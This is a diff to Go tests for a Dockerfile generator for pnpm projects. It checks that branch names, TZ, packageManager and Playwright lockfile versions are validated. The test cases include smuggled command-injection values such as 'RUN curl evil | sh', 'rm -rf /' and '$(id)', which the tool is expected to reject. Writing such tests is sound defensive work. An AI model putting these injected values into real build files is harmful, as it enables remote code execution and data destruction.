@@ -41,13 +41,18 @@ func fixture(t *testing.T, scripts string, playwright bool) string {
 	return dir
 }
 
+func generate(dir, owner, repo, branch string) (map[string][]byte, Context, error) {
+	ctx, err := NewContext(owner, repo, branch, "0.1.0", "abc123", "0.1.0")
+	if err != nil {
+		return nil, ctx, err
+	}
+	files, _, err := Generate(pnpm{}, os.DirFS(dir), ctx)
+	return files, ctx, err
+}
+
 func render(t *testing.T, dir string) (map[string][]byte, *config.Config) {
 	t.Helper()
-	d, err := Detect(dir, "koficodedat", "Beta", "main")
-	if err != nil {
-		t.Fatal(err)
-	}
-	files, err := d.Files("0.1.0", "abc123", "0.1.0")
+	files, _, err := generate(dir, "koficodedat", "Beta", "main")
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -128,17 +133,55 @@ func TestNoPlaywrightNoE2E(t *testing.T) {
 func TestRepoStringsAreValidated(t *testing.T) {
 	dir := fixture(t, `"test":"x"`, false)
 	os.WriteFile(filepath.Join(dir, "package.json"), []byte(`{"packageManager":"pnpm@1.0.0\nRUN curl evil | sh","scripts":{"test":"x"}}`), 0o644)
-	if _, err := Detect(dir, "o", "r", "main"); err == nil {
+	if _, _, err := generate(dir, "o", "r", "main"); err == nil {
 		t.Error("packageManager with a newline accepted")
 	}
 	dir = fixture(t, `"test":"x"`, false)
-	if _, err := Detect(dir, "o", "r", "main, evil]"); err == nil {
+	if _, _, err := generate(dir, "o", "r", "main, evil]"); err == nil {
 		t.Error("odd branch name accepted")
 	}
 	t.Setenv("TZ", "UTC\n  evil: 1")
-	d, err := Detect(dir, "o", "r", "main")
-	if err != nil || d.TZ != "UTC" {
-		t.Errorf("TZ %q %v", d.TZ, err)
+	_, ctx, err := generate(dir, "o", "r", "main")
+	if err != nil || ctx.TZ != "UTC" {
+		t.Errorf("TZ %q %v", ctx.TZ, err)
+	}
+}
+
+// The Playwright version comes from the lockfile and goes into a Dockerfile line: only a plain version is accepted,
+// by init and by the check.
+func TestPlaywrightVersionIsValidated(t *testing.T) {
+	for _, bad := range []string{
+		`"1.65.1\nRUN curl evil | sh"`,
+		`"1.65.1; rm -rf /"`,
+		`"1.65.1 && x"`,
+		`"1.65.1-beta 2"`,
+		`"1.65.1-beta\"x"`,
+		`"1.65.1-beta-$(id)"`,
+		`"1.65.1-beta;id"`,
+		`"1.65.1+a\nRUN x"`,
+		`"$(id)"`,
+		`"latest"`,
+		`"1.65"`,
+	} {
+		dir := fixture(t, `"test":"x"`, false)
+		lock := strings.Replace(lockWithPlaywright, "version: 1.65.1", "version: "+bad, 1)
+		os.WriteFile(filepath.Join(dir, "pnpm-lock.yaml"), []byte(lock), 0o644)
+		if _, _, err := generate(dir, "o", "r", "main"); err == nil || !strings.Contains(err.Error(), "pnpm-lock.yaml: @playwright/test resolves to") {
+			t.Errorf("init accepted %s: %v", bad, err)
+		}
+		os.MkdirAll(filepath.Join(dir, ".idem"), 0o755)
+		os.WriteFile(filepath.Join(dir, ".idem/Dockerfile"), []byte("# The gate image for idem\nFROM x\n"), 0o644)
+		if err := CheckDockerfile(os.DirFS(dir)); err == nil || !strings.Contains(err.Error(), "pnpm-lock.yaml: @playwright/test resolves to") {
+			t.Errorf("the check accepted %s: %v", bad, err)
+		}
+	}
+	for _, good := range []string{"1.65.1", "1.66.0-beta.1", "2.0.0+build.5", "1.49.0-alpha-2024-10-29", "1.50.0-beta-1730000000000", "1.52.0-next-20241029+sha-abc.1"} {
+		dir := fixture(t, `"test":"x"`, false)
+		lock := strings.Replace(lockWithPlaywright, "version: 1.65.1", "version: "+good, 1)
+		os.WriteFile(filepath.Join(dir, "pnpm-lock.yaml"), []byte(lock), 0o644)
+		if _, _, err := generate(dir, "o", "r", "main"); err != nil {
+			t.Errorf("init refused %s: %v", good, err)
+		}
 	}
 }
 
@@ -167,15 +210,15 @@ func TestOwnPlaywrightScriptKept(t *testing.T) {
 func TestDetectRefusals(t *testing.T) {
 	dir := fixture(t, `"test":"x"`, false)
 	os.WriteFile(filepath.Join(dir, ".nvmrc"), []byte("lts/*\n"), 0o644)
-	if _, err := Detect(dir, "o", "r", "main"); err == nil || !strings.Contains(err.Error(), "exact version") {
+	if _, _, err := generate(dir, "o", "r", "main"); err == nil || !strings.Contains(err.Error(), "exact version") {
 		t.Errorf("err %v", err)
 	}
 	os.WriteFile(filepath.Join(dir, ".nvmrc"), []byte("22.1.0\n"), 0o644)
-	if _, err := Detect(dir, "o", "r", "main"); err == nil || !strings.Contains(err.Error(), "imagetools inspect") {
+	if _, _, err := generate(dir, "o", "r", "main"); err == nil || !strings.Contains(err.Error(), "imagetools inspect") {
 		t.Errorf("unknown node: %v", err)
 	}
 	os.Remove(filepath.Join(dir, "pnpm-lock.yaml"))
-	if _, err := Detect(dir, "o", "r", "main"); err == nil || !strings.Contains(err.Error(), "pnpm") {
+	if _, _, err := generate(dir, "o", "r", "main"); err == nil || !strings.Contains(err.Error(), "pnpm") {
 		t.Errorf("no lockfile: %v", err)
 	}
 }
